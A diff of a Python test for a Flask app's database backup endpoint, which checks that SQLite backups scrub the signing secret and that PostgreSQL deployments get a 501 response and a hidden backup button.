     assert db.get_setting("telegram_chat_id") == "-10012345"
 
-    # 5. DB backup scrubs flask_secret_key while preserving other settings & tables
+    # 5. DB backup: SQLite scrubs flask_secret_key; PostgreSQL returns 501 & hides UI button
     db.set_setting("flask_secret_key", "super-secret-flask-signing-key-xyz")
     r_bak = client.get("/settings/backup/db")
-    assert r_bak.status_code == 200
-    tmp = tempfile.NamedTemporaryFile(suffix=".db", delete=False)
-    try:
-        tmp.write(r_bak.data)
-        tmp.close()
-        conn = sqlite3.connect(tmp.name)
+    if db.is_sqlite:
+        assert r_bak.status_code == 200
+        tmp = tempfile.NamedTemporaryFile(suffix=".db", delete=False)
         try:
-            row_secret = conn.execute(
-                "SELECT value FROM settings WHERE key = 'flask_secret_key'"
-            ).fetchone()
-            assert row_secret is None, "flask_secret_key must be scrubbed from DB backup"
-            row_ret = conn.execute(
-                "SELECT value FROM settings WHERE key = 'log_retention_days'"
-            ).fetchone()
-            assert row_ret is not None and row_ret[0] == "5"
+            tmp.write(r_bak.data)
+            tmp.close()
+            conn = sqlite3.connect(tmp.name)
+            try:
+                row_secret = conn.execute(
+                    "SELECT value FROM settings WHERE key = 'flask_secret_key'"
+                ).fetchone()
+                assert row_secret is None, "flask_secret_key must be scrubbed from DB backup"
+                row_ret = conn.execute(
+                    "SELECT value FROM settings WHERE key = 'log_retention_days'"
+                ).fetchone()
+                assert row_ret is not None and row_ret[0] == "5"
+            finally:
+                conn.close()
         finally:
-            conn.close()
-    finally:
-        if os.path.exists(tmp.name):
-            os.remove(tmp.name)
-    # Live DB still retains flask_secret_key
-    assert db.get_setting("flask_secret_key") == "super-secret-flask-signing-key-xyz"
+            if os.path.exists(tmp.name):
+                os.remove(tmp.name)
+        # Live DB still retains flask_secret_key
+        assert db.get_setting("flask_secret_key") == "super-secret-flask-signing-key-xyz"
+    else:
+        assert r_bak.status_code == 501
+        assert r_bak.get_json()["error"] == "sqlite_backup_unavailable_on_postgres"
+        settings_html = client.get("/settings").get_data(as_text=True)
+        assert "/settings/backup/db" not in settings_html
+        assert "pg_dump" in settings_html
